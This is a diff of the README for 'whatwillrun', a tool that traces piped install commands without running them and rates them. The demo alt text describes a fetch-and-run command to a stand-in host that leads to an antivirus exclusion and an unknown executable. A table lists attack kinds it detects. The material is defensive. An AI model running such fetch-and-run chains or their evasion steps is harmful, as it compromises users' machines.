@@ -1,20 +1,77 @@
+<div align="center">
+
 # whatwillrun
 
 **See what will really run before you paste a command.**
 
-English · [Français](README.fr.md)
+[![PyPI](https://img.shields.io/pypi/v/whatwillrun)](https://pypi.org/project/whatwillrun/) [![Python](https://img.shields.io/pypi/pyversions/whatwillrun)](https://pypi.org/project/whatwillrun/) [![CI](https://github.com/a12-shift/whatwillrun/actions/workflows/ci.yml/badge.svg)](https://github.com/a12-shift/whatwillrun/actions/workflows/ci.yml) [![License: MIT](https://img.shields.io/badge/license-MIT-blue)](LICENSE)
+
+[Install](#install) · [Usage](#usage) · [What it catches](#what-it-catches) · [Accuracy](#accuracy) · [Limits](#limits) · [Privacy](#privacy) · [Français](README.fr.md)
 
 <picture>
   <source media="(max-width: 600px)" srcset="docs/demo-phone.svg">
   <img src="docs/demo.svg" width="100%" alt="The camera falls into the command irm https://setup.example/ps | iex. Inside the address there is an encrypted PowerShell script, which hides a second one, which starts update.ps1 as administrator in a hidden window. That script is encrypted too: it tells the antivirus to ignore a folder and unpacks 1.exe there, a program unknown to VirusTotal. A STOP sign covers the screen, then the seven steps and four reasons are listed.">
 </picture>
 
-`irm … | iex` and `curl … | sh` run a page that you have not seen. That page often fetches another script, which fetches a program. whatwillrun follows the whole chain without running any of it, shows you each step and where it comes from, and gives one of three answers.
+<sub>A harmless copy of a real campaign, spread by fake GitHub projects. The site does not exist and the programs are a few zeros.</sub>
 
-The picture above is a harmless copy of a real campaign, spread by fake GitHub projects. The site does not exist and the programs are a few zeros. The tool follows the original script down to its last program too.
+</div>
+
+`irm … | iex` and `curl … | sh` run a script that you have not read. That script often fetches another one, which fetches a program. whatwillrun follows the whole chain without running any of it, shows you each step and where it comes from, then answers **STOP**, **CHECK FIRST** or **NOTHING FOUND**.
+
+- Reads PowerShell, sh, bash and batch files the way the real interpreter would, on an imaginary computer.
+- Opens code hidden in base64, gzip, XOR or AES, and commands cut in pieces to escape a search.
+- Takes a command, an address, a GitHub project, a file or a SHA-256 fingerprint.
+- Lists what it could not check, and never says "safe".
+- Works on Windows, macOS and Linux, in English and French. You need no account and no key.
+
+## Install
+
+With [uv](https://docs.astral.sh/uv/) or [pipx](https://pipx.pypa.io/), and Python 3.11 or later:
+
+```sh
+uv tool install whatwillrun
+```
+
+```sh
+pipx install whatwillrun
+```
+
+To try it once without installing it, type `uvx whatwillrun`.
+
+## Usage
+
+Put the command between quotes:
+
+```console
+$ whatwillrun "curl -fsSL https://bun.sh/install | bash"
+Reading the addresses found here. Their owners can see that somebody is looking (--offline to avoid it).
+NOTHING FOUND. I followed every step and nothing stood out.
+
+What will run
+   1. your command
+   2.   install (shell script)  7.6 KB
+        https://bun.sh/install
+   3.     bun (program)         80 MB, in bun-linux-x64.zip
+          https://github.com/oven-sh/bun/releases/latest/download/bun-linux-x64.zip
+      2 more step(s) in code that this command would not reach
+
+Where it comes from
+  - bun.sh
+  - oven-sh/bun: 97 554 stars, created in 2021, owner with 3 869 followers
+
+Not checked
+  - bun: I neither opened nor ran it. I only compared its fingerprint.
+  - VirusTotal was not asked: set VT_API_KEY (free) to compare fingerprints.
+
+What to do
+  This is not a guarantee: check that the address is the one of the project that you want.
+```
+
+With a command that you do not trust, type `whatwillrun` alone and paste the command when it asks. Nothing in it can reach your terminal that way. If you forget the quotes, your terminal runs what comes after the `|`.
 
 <details>
-<summary>The whole answer, as text</summary>
+<summary>What a STOP looks like: the whole answer to the command in the animation</summary>
 
 ```text
 STOP. Do not run this.
@@ -59,99 +116,113 @@ What to do
 
 </details>
 
-## Install
-
-You need [uv](https://docs.astral.sh/uv/) (or pipx) and Python 3.11 or later. It works on Windows, macOS and Linux.
+It also takes an address, a GitHub project or a file:
 
 ```sh
-uv tool install whatwillrun
-```
-
-## Use
-
-Type `whatwillrun`, paste the command, press Enter on an empty line:
-
-```console
-$ whatwillrun
-Paste the command, then press Enter on an empty line. It will be read, never run.
-```
-
-This is the best way with a command that you do not trust, because nothing in it can reach your terminal. When you give the command directly, put it between quotes: without them, your terminal runs what comes after the `|`.
-
-It also takes an address, a GitHub project, a file or a SHA-256 fingerprint:
-
-```sh
-whatwillrun "curl -fsSL https://bun.sh/install | bash"
 whatwillrun https://example.com/install.sh
 whatwillrun astral-sh/uv
 whatwillrun ./setup.ps1
 ```
 
+### The three answers
+
 | Answer | Exit code | Meaning |
-|---|---|---|
+|---|:-:|---|
 | STOP | 2 | It does something that an ordinary installer has no reason to do. |
 | CHECK FIRST | 1 | One thing is odd, or a step could not be followed. The answer says which. |
 | NOTHING FOUND | 0 | Every step was followed or recognised, and nothing stood out. This is not a guarantee. |
 
-Exit code 3 means that the check itself failed. `--json` prints the full report, `--offline` contacts nobody, `--lang fr` answers in French, and `--infected` tells you what to do if you already ran the command.
+Exit code 3 means that the check itself failed.
 
-The tool never says "safe". It cannot know that.
+### Options
 
-### When you want to know why
+| Option | What it does |
+|---|---|
+| `--deep` | Looks for the reason of an alarm (see below) |
+| `--infected` | Tells you what to do if you already ran the command |
+| `--json` | Prints the full report as JSON |
+| `--offline` | Reads the text only and contacts nobody |
+| `--lang en`, `--lang fr` | Chooses the language of the answer |
+| `--shell powershell`, `shell` or `batch` | Corrects the language of the command when the guess is wrong |
 
-A STOP on a program can be a mistake: antivirus engines often report honest tools. `--deep` looks for the reason of the alarm.
+### Is it a false alarm?
+
+Antivirus engines often report honest tools. `--deep` checks whether the big engines agree, whether the name they give is the name of the project itself, and whether the file was published by the account that published the older versions.
 
 ```sh
 whatwillrun --deep SpecterOps/SharpHound
 ```
 
-It looks at how many of the big engines agree, whether the name they give is the name of the project itself, and whether the file was published by the account that published the older versions. If all of this explains the alarm, the STOP becomes CHECK FIRST, with the explanation: this is a dangerous tool, but an honest one, or a false alarm. It never becomes NOTHING FOUND.
+If all of this explains the alarm, STOP becomes CHECK FIRST, with the explanation. It never becomes NOTHING FOUND. What is written in a script, such as an antivirus turned off or passwords stolen, is never excused, whoever wrote it. Neither a valid signature nor a sandbox that says "harmless" counts in its favour, because I measured that malware has them too.
 
-Some things never reassure it, because I measured that malware has them too: a valid signature, a sandbox that says "harmless", no detection on a file that nobody has seen or on an archive that nobody could open. And what is written in a script (antivirus turned off, passwords stolen) is never lifted, whoever wrote it.
+### Optional keys
 
-## What it can follow
+All three are free, and are read from the environment.
 
-- PowerShell, sh and bash, and batch files. The scripts are never run: the tool works out the variables, the conditions, the functions and what `sed`, `grep` or `awk` would print, then follows the addresses it finds.
-- Code hidden in base64, gzip, XOR, AES or numbers, and commands cut in pieces to escape a search.
-- Pages that fill your clipboard and ask for "Windows + R" (ClickFix), mshta, DNS and finger tricks, programs loaded in memory.
-- Programs and archives. It compares their fingerprint with VirusTotal and MalwareBazaar if you give it their keys, or with the free register of Team Cymru, and shows how old and how followed the GitHub project is. When nobody knows a program yet, it looks for it in the catalogue of winget: is it the very file that Microsoft lists, or does it come from the place where its publisher puts its programs?
+| Variable | What it adds |
+|---|---|
+| `VT_API_KEY` | What the antivirus engines of [VirusTotal](https://docs.virustotal.com/docs/please-give-me-an-api-key) say about a program |
+| `ABUSECH_AUTH_KEY` | The malware collection of [MalwareBazaar](https://auth.abuse.ch/), for a non-commercial use only |
+| `GITHUB_TOKEN` | More than 60 questions an hour to GitHub |
 
-All the signals, with their weight, are in [docs/signals.md](docs/signals.md).
+## What it catches
 
-## How often it is right
+| | For example |
+|---|---|
+| Hidden code | encrypted with its key next to it, kept in a picture, sent by a DNS server, loaded in memory only |
+| Antivirus evasion | antivirus turned off, a program run from a folder that it was told to ignore, an archive whose password is in the script |
+| Lures | fake captchas that ask for "Windows + R" (ClickFix), site names with look-alike letters, a page that shows something else to browsers |
+| Theft | passwords, keys or wallets read and sent away, keyboard recorded, fake password window |
+| Control | remote control session, SSH key added for later, program that starts with the computer |
+| Damage | disk, backups or system folders erased |
+| Bad reputation | known malware, GitHub account without any history, signature taken back by its issuer |
 
-I ran it on the install commands of 103 known projects (uv, Rust, Homebrew, Docker, Scoop…) and on 55 harmless copies of known attacks that I wrote from public descriptions. Then I gave it, with a key for VirusTotal, the fingerprints of 115 official programs and of 135 files that security companies published as malicious. The last rows are 100 other Windows installers and 100 malware of the last two days, without any key.
+The strongest signals give STOP on their own. The others need two of different kinds, because some honest installers do one of these things. The full list is in [docs/signals.md](docs/signals.md).
+
+## How it works
+
+1. It removes what hides the text, such as invisible characters and letters of another alphabet.
+2. It reads the script and works out the variables, the conditions, the functions and what `sed`, `grep` or `awk` would print.
+3. It fetches what the script would have fetched, opens it if it is encoded or compressed, and starts again with it.
+4. It compares the fingerprint of each program with VirusTotal, MalwareBazaar or the free register of Team Cymru. If nobody knows the program, it looks in the catalogue of winget for the same file, or for the place where its publisher puts its programs.
+5. It weighs the signals and the missing parts. A step that it could not follow forbids NOTHING FOUND.
+
+The tool has no code that can start a program or write a file, and a test checks it.
+
+## Accuracy
+
+These are first tries, on commands and files that the tool had never met. It received only the fingerprint of the programs and of the malware:
 
 | | Number | STOP | CHECK FIRST | NOTHING FOUND |
 |---|--:|--:|--:|--:|
-| Installers used while writing the tool | 41 | 0 | 5 | 36 |
-| Installers never seen before, **first try** | 62 | 1 | 19 | 42 |
-| The same 62, after my corrections | 62 | 0 | 10 | 52 |
-| Copies of attacks, **first try** | 55 | 11 | 34 | 10 |
-| The same 55, after my corrections | 55 | 44 | 11 | 0 |
-| Official programs, by fingerprint, **first try** | 75 | 1 | 18 | 56 |
-| Malicious files, by fingerprint, **first try** | 95 | 52 | 42 | 1 |
-| The same 95, after my correction | 95 | 52 | 43 | 0 |
-| Other official archives, **first try** | 40 | 1 | 21 | 18 |
-| Other malicious archives, **first try** | 40 | 19 | 21 | 0 |
-| The same 115 official files, with the catalogue of winget | 115 | 2 | 19 | 94 |
-| The same 135 malicious files, with the catalogue of winget | 135 | 71 | 64 | 0 |
-| Windows installers, without a key, **first try** | 100 | 0 | 42 | 58 |
-| The same 100, after my corrections | 100 | 0 | 34 | 66 |
-| Malware of the last two days, without a key, **first try** | 100 | 7 | 93 | 0 |
+| Install commands of known projects | 62 | 1 | 19 | 42 |
+| Official programs, with keys | 115 | 2 | 39 | 74 |
+| Official Windows installers, without a key | 100 | 0 | 42 | 58 |
+| Harmless copies of known attacks | 55 | 11 | 34 | 10 |
+| Published malware, with keys | 135 | 71 | 63 | 1 |
+| Malware of the last two days, without a key | 100 | 7 | 93 | 0 |
 
-Look at the "first try" rows to know what to expect from a script the tool has never met. They include one false alarm (winutil), three installers where it answered NOTHING FOUND after missing a step, ten attacks and one fake game that it did not see. I corrected those, so the other rows are flattering. Two official programs that many antivirus engines report still get STOP. When nobody knows a file yet, the best answer you can get is CHECK FIRST. The details and the raw results are in [docs/measures.md](docs/measures.md), and `python bench/run.py attacks` does it again on your computer.
+Its mistakes were a false alarm on winutil, three installers declared NOTHING FOUND although it had missed a step, and eleven traps that it did not see. I corrected those. On the same lists, nothing malicious gets NOTHING FOUND any more, and two official programs that many antivirus engines report still get STOP. Those corrected results are flattering, so expect the ones above from a script that the tool has never met.
 
-## What it does not do
+When nobody knows a program yet, CHECK FIRST is the best answer that you can get.
+
+The method, the corrected results and every mistake are in [docs/measures.md](docs/measures.md). To measure the attacks again, clone the project and run `uv run python bench/run.py attacks`. It asks nothing to any site and takes a second.
+
+## Limits
 
 - It does not open programs. If the only thing wrong is inside a new `.exe`, you get "unknown to VirusTotal", which is a reason to wait, and no more.
+- It names npm, pip, winget and Docker packages without opening them.
+- In Python, JavaScript and VBScript, it only searches for known signs.
 - It trusts the site of a publisher that winget has known for a year. If that site was hacked this morning, the new file looks normal. The answer says so.
-- npm, pip, winget or Docker packages are named, not opened. [GuardDog](https://github.com/DataDog/guarddog) does that for npm and PyPI.
-- In Python, JavaScript and VBScript it only searches for known signs.
 - It does not recognise every copy of a known project. `--deep` warns you when a project takes the name of a much better known one, but a copy can choose another name.
-- A site can send me one page and send you another. The tool asks twice, as the command and as a browser, and tells you when the answers differ, but a careful attacker can still choose by country or by hour.
+- A site can send one page to the tool and another one to you. The tool asks twice, as the command and as a browser, and tells you when the answers differ, but a careful attacker can still choose by country or by hour.
 
-## Who is contacted
+## Privacy
+
+There are no statistics, and nothing is written on your disk. VirusTotal, MalwareBazaar and Team Cymru receive fingerprints, never files. The sites of the command are really contacted, so the owner of a trap can see that somebody looked at it. `--offline` contacts nobody.
+
+<details>
+<summary>Who is contacted, with what, and when</summary>
 
 | Who | What they receive | When |
 |---|---|---|
@@ -162,11 +233,9 @@ Look at the "first try" rows to know what to expect from a script the tool has n
 | [Team Cymru](https://hash.cymru.com/), through the DNS of Cloudflare | Fingerprints of programs, never files | When VirusTotal has no key, no answer left for today or has never seen the file |
 | [winget](https://github.com/microsoft/winget-pkgs), the catalogue of Microsoft | A download of its index (4 MB), then the pages of up to four packages with a similar name. GitHub is asked how old a package is | When no engine reports a program and nobody vouches for it |
 
-Nothing else leaves your computer and there are no statistics. Nothing is written on your disk. The owner of a trap can see that somebody looked at it.
+</details>
 
-The three keys are free and optional, and are read from the environment: `VT_API_KEY` for [VirusTotal](https://docs.virustotal.com/docs/please-give-me-an-api-key), `ABUSECH_AUTH_KEY` for [MalwareBazaar](https://auth.abuse.ch/) (its rules only allow a non-commercial use), `GITHUB_TOKEN` to ask GitHub more than 60 questions an hour.
-
-## With Claude Code
+## Claude Code plugin
 
 The repository is also a plugin. It tells Claude to check a command before suggesting that you run it, and when you ask "can I install this?". Claude may make the answer stricter, never softer.
 
@@ -175,17 +244,19 @@ The repository is also a plugin. It tells Claude to check a command before sugge
 /plugin install whatwillrun@whatwillrun
 ```
 
-## Other tools
+## Related projects
 
-I looked for one that took any command and followed it to the end, and did not find it. These do neighbouring jobs:
+I looked for a tool that took any command and followed it to the end, and did not find one. These do neighbouring jobs:
 
 - [GuardDog](https://github.com/DataDog/guarddog) looks inside PyPI and npm packages.
 - [SkillSpector](https://github.com/NVIDIA/SkillSpector), [agent-scan](https://github.com/snyk/agent-scan), [skill-scanner](https://github.com/cisco-ai-defense/skill-scanner) and [repo-forensics](https://github.com/alexgreensh/repo-forensics) read agent skills and MCP servers.
 - [lurecheck](https://github.com/sadougu/lurecheck) recognises fake GitHub projects.
 - [aeppo](https://github.com/emanuellzoe/aeppo) examines a project before you open it, and what is already installed.
 
-## Help
+## Contributing
 
-A wrong answer is the most useful thing you can send me: [open an issue](https://github.com/a12-shift/whatwillrun/issues/new/choose) with the command. [CONTRIBUTING.md](CONTRIBUTING.md) explains how the code is organised. For a way to fool the tool, see [SECURITY.md](SECURITY.md).
+A wrong answer is the most useful thing you can send me: [open an issue](https://github.com/a12-shift/whatwillrun/issues/new/choose) with the command. [CONTRIBUTING.md](CONTRIBUTING.md) explains how to set up the project and how the code is organised. If you found a way to fool the tool, read [SECURITY.md](SECURITY.md) first.
+
+## License
 
 [MIT](LICENSE). The pictures use the font JetBrains Mono, under the [Open Font License](docs/font-license.txt).
